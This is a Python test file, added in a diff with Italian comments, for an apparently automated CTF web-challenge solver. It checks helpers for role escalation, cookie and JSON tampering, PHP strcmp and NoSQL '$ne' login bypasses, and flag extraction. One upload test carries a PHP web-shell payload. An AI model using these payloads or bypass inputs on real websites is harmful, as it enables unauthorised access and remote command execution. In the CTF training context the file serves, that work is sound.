@@ -1,0 +1,219 @@
+#!/usr/bin/env python3
+"""Check minimale delle funzioni pure del motore generale (niente rete).
+   Esegui:  python3 test_cysec.py"""
+import base64
+import importlib.util
+from importlib.machinery import SourceFileLoader
+
+_loader = SourceFileLoader("cysecmod", "./solver")
+_spec = importlib.util.spec_from_loader("cysecmod", _loader)
+m = importlib.util.module_from_spec(_spec)
+_loader.exec_module(m)
+
+
+def test_elevate_bool_role_num():
+    assert "true" in m.elevate("false")
+    assert "admin" in m.elevate("user")
+    assert any(x.isdigit() and int(x) > 1000 for x in m.elevate("5")), "numero -> max"
+    assert "0" in m.elevate("10") and "-1" in m.elevate("10"), "numero -> gratis/negativo"
+    # base64: dXNlcg== == 'user' -> deve proporre base64 di 'admin'
+    assert base64.b64encode(b"admin").decode() in m.elevate("dXNlcg==")
+
+
+def test_elevate_no_false_positive_on_session_id():
+    # un ID di sessione casuale con uno '0' dentro NON deve generare varianti
+    assert m._forge_variants("a0b1c2d3e4f5sessionid") == []
+
+
+def test_fragments():
+    html = 'ecco la prima parte della flag: "flag{you_" poi altro'
+    js = '/* seconda parte della flag: "in_the_browser}" */'
+    assert "flag{you_" in m._fragments(html)
+    assert "in_the_browser}" in m._fragments(js)
+
+
+def test_js_hits_key_and_cipher():
+    js = "var s3cr37='ML4czctKUzigEeuR'; AES_decrypt('U2FsdGVkX1aaaaaaaaaaaaaa', s3cr37);"
+    hits = dict((k, v) for k, v in m._js_hits(js))
+    assert hits.get("s3cr37") == "ML4czctKUzigEeuR"
+    assert any(v.startswith("U2FsdGVk") for v in hits.values())
+
+
+def test_attr_quoted_and_unquoted():
+    assert m._attr("<input name=input />", "name") == "input"       # senza apici
+    assert m._attr('<input name="user">', "name") == "user"
+    assert m._attr("<form method='post'>", "method") == "post"
+    assert m._attr("<input type=text>", "value") is None
+
+
+def test_inventory_form_unquoted_default_get():
+    m._cj.clear()
+    page = {"url": "http://h/", "status": 200, "headers": {},
+            "body": "<form>Input:<input name=input /></form>"}
+    inv = m.inventory([page])
+    assert len(inv["forms"]) == 1
+    f = inv["forms"][0]
+    assert f["method"] == "GET"                      # niente method -> GET (default HTML)
+    assert ("input", "text", "") in f["fields"]      # attributo senza apici letto
+
+
+def test_broad_flags_nonstandard():
+    assert "CTF{abc_123}" in m._broad_flags("blah CTF{abc_123} blah")   # altro wrapper
+    assert "la_mia_flag_segreta" in m._broad_flags("The flag is: la_mia_flag_segreta")
+    enc = base64.b64encode(b"flag{dentro_base64}").decode()
+    assert "flag{dentro_base64}" in m._broad_flags("token " + enc)       # flag in base64
+    assert m._broad_flags("body { color: red; margin: 0 }") == []        # CSS non e' flag
+
+
+def test_is_fail():
+    assert m._is_fail("Invalid username or password!")
+    assert m._is_fail("Credenziali errate, riprova")
+    assert not m._is_fail("Welcome admin! ROLE: admin")
+
+
+def test_wordlist_from_site():
+    page = {"url": "http://h/login.php", "status": 200, "headers": {},
+            "body": '<a href="authenticate.php">x</a><form action="admin/panel.php">'
+                    '</form><!-- backup.zip --> <div id="secretArea">'}
+    w = m._wordlist([page])
+    assert "authenticate.php" in w and "authenticate" in w   # filename e stem
+    assert "panel.php" in w                                   # da segmento di path
+    assert "backup" in w                                      # token da commento
+    assert "secretarea" in w                                  # da id, minuscolo
+
+
+def test_letters_cred_no_digits():
+    c = m._letters_cred()
+    assert c.startswith("cysec") and not any(ch.isdigit() for ch in c)
+
+
+def test_cookie_views_base64():
+    v = base64.b64encode(b"2026/12/12-1-pippo").decode()
+    views = list(m._cookie_views(v))
+    dec = [d for d, _ in views if "pippo" in d]
+    assert dec, "deve decodificare il base64 di testo"
+    # la ricodifica di uno swap deve ridare base64 valido
+    _, reenc = [vw for vw in views if "pippo" in vw[0]][0]
+    assert base64.b64decode(reenc("2026/12/12-1-admin") + "==").decode() == "2026/12/12-1-admin"
+
+
+def test_fill_login_keep_one_submit():
+    form = {"action": "/i.php", "method": "POST",
+            "fields": [("username", "text", ""), ("password", "password", ""),
+                       ("login", "submit", "Log In"), ("register", "submit", "Arruolati")]}
+    d = m._fill_login(form, "u", "p", keep=("login", "log in"))
+    assert "login" in d and "register" not in d, "con piu' submit, tieni solo quello giusto"
+    d2 = m._fill_login(form, "u", "p", keep=("regist", "arruol"))
+    assert "register" in d2 and "login" not in d2
+
+
+def test_tamper_json():
+    o = m._tamper_json({"username": "foo", "is_admin": 0})
+    assert o["is_admin"] == 1                                   # Useless login
+    cart = m._tamper_json({"flag": {"price": 100, "qty": 1, "item_id": 1}})
+    assert cart["flag"]["price"] == 1 and cart["flag"]["qty"] == 1  # meme shop (>0)
+    assert m._tamper_json({"saldo": 10})["saldo"] == 999999          # ricco
+    assert m._tamper_json({"role": "user"})["role"] == "admin"
+
+
+def test_juggle_variants():
+    form = {"action": "/i.php", "method": "POST",
+            "fields": [("password", "password", ""), ("login", "submit", "Go"),
+                       ("csrf", "hidden", "tok")]}
+    vs = m._juggle_variants(form)
+    assert {"password[]": "x", "login": "Go", "csrf": "tok"} in vs   # PHP strcmp
+    assert any("password[$ne]" in d for d in vs)                     # NoSQL $ne
+
+
+def test_candidate_values():
+    pages = [{"body": "<select name=how><option value=now>now</option>"
+                      "<option value=please>please</option></select>"
+                      "case 'pretty please': echo $FLAG;"}]
+    c = m._candidate_values(pages)
+    assert "pretty please" in c                     # frase da switch
+    assert "now" in c and "please" in c             # valori delle option
+    assert c.index("pretty please") < c.index("now")  # le frasi vengono prima
+
+
+def test_assemble_flag():
+    # pezzi sparsi nella pagina (Sito vuoto) -> ricomposti
+    assert m._assemble_flag(["flag{you_", "can_t_see_me_", "in_the_browser}"]) == \
+        "flag{you_can_t_see_me_in_the_browser}"
+    assert m._assemble_flag(["ciao", "mondo"]) is None          # niente inizio flag{
+    assert m._assemble_flag([]) is None
+
+
+def test_multipart_builds_file_part():
+    body, bnd = m._multipart({"submit": "Upload"}, "file", "s.php",
+                             b'<?php system($_GET["c"]);?>', "image/gif")
+    assert ("boundary" not in bnd) and bnd in body.decode("latin1")
+    assert b'name="file"; filename="s.php"' in body
+    assert b'name="submit"' in body and body.rstrip().endswith(b"--")
+
+
+def test_harden_records_to_script():
+    m.TRACE.clear()
+    k = list(m.HARDEN)[0]
+    m._harden_show([k])
+    n1 = len(m.TRACE)
+    assert n1 == len(m.HARDEN[k]) and all(cmd for _, cmd in m.TRACE)
+    m._harden_show([k])                       # ri-mostra: niente duplicati nello script
+    assert len(m.TRACE) == n1
+    m.TRACE.clear()
+
+
+def test_js_endpoints_finds_ajax():
+    """Scopre l'endpoint nascosto nel JS (es. TIMP: $.post('/handler.php',{cmd})."""
+    js = """Terminal.prototype.handleCmd = function () {
+        $.post('/handler.php', { cmd: cmdVal }, function (response) {});
+    };"""
+    params, forms = {}, []
+    m._js_endpoints(js, "http://x.test/", "x.test", params, forms)
+    acts = [(f["action"], [n for n, _, _ in f["fields"]]) for f in forms]
+    assert ("http://x.test/handler.php", ["cmd"]) in acts
+
+
+def test_guided_try_reports_flag():
+    """Il guidato esegue il 'run' della pista e, se trova la flag, la annuncia."""
+    import io, contextlib
+    alt = {"t": "x", "term": ["a"], "chrome": ["b"],
+           "run": lambda got: got.add("flag{guided_ok}")}
+    buf = io.StringIO()
+    with contextlib.redirect_stdout(buf):
+        m._guided_try(1, alt)
+    out = buf.getvalue()
+    assert "flag{guided_ok}" in out and "FLAG TROVATA" in out
+    assert not m.LIVE and not m.VERBOSE          # i flag live vengono ripristinati
+
+
+def test_solved_menu_saves_script_noninteractive():
+    """A flag trovata (non interattivo) deve comunque mostrare i comandi e salvare solve.sh."""
+    import io, os, sys, contextlib
+    m.TRACE.clear()
+    m.TRACE.append(("passo 1", "curl -i 'http://x/'"))
+    old, sys.stdin = sys.stdin, io.StringIO("")   # forza non-interattivo
+    cwd = os.getcwd(); os.chdir("/tmp")
+    try:
+        buf = io.StringIO()
+        with contextlib.redirect_stdout(buf):
+            m._solved_menu()
+        assert "curl -i 'http://x/'" in buf.getvalue()
+        assert os.path.exists("/tmp/solve.sh")
+        assert "curl -i 'http://x/'" in open("/tmp/solve.sh").read()
+    finally:
+        sys.stdin = old; os.chdir(cwd)
+        if os.path.exists("/tmp/solve.sh"):
+            os.remove("/tmp/solve.sh")
+        m.TRACE.clear()
+
+
+if __name__ == "__main__":
+    import sys
+    n = 0
+    for name, fn in sorted(globals().items()):
+        if name.startswith("test_") and callable(fn):
+            fn()
+            n += 1
+            print(f"  ok  {name}")
+    print(f"\n{n} test passati")
+    sys.exit(0)
